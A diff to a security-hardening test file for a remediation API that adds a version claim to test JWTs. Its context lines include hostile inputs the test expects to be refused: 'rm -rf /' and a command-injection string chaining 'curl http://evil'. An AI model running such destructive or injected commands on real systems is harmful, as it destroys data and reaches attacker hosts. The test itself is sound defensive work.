@@ -66,7 +66,7 @@ describe('paranoia — security hardening', () => {
     const dev: any = await prisma.device.create({
       data: { id: 'dev_paranoia_' + Math.random().toString(36).slice(2, 8), tenantId: tenant.id, hostname: 'paranoia', os: 'Linux', osVersion: '22.04', arch: 'x64', criticality: 1, group: 'default' } as any,
     });
-    const op = `Bearer ${jwt.sign({ sub: 'paranoia-op', email: 'paranoia@test.local', role: 'Operator', tenantId: tenant.id }, JWT_SECRET, { expiresIn: '1h' })}`;
+    const op = `Bearer ${jwt.sign({ sub: 'paranoia-op', email: 'paranoia@test.local', role: 'Operator', tenantId: tenant.id , ver: 1 }, JWT_SECRET, { expiresIn: '1h' })}`;
     try {
       for (const evil of ['rm -rf /', 'patch_install; curl http://evil']) {
         const r = await request(app).post('/api/v1/remediations').set('Authorization', op)
@@ -84,7 +84,7 @@ describe('paranoia — security hardening', () => {
   });
 
   it('JWT tamper rejected', () => {
-    const token = jwt.sign({ sub: 'u_admin', role: 'SuperAdmin' }, JWT_SECRET, { expiresIn: '1h' });
+    const token = jwt.sign({ sub: 'u_admin', role: 'SuperAdmin' , ver: 1 }, JWT_SECRET, { expiresIn: '1h' });
     const tampered = token.slice(0, -5) + 'XXXXX';
     expect(() => jwt.verify(tampered, JWT_SECRET)).toThrow();
   });
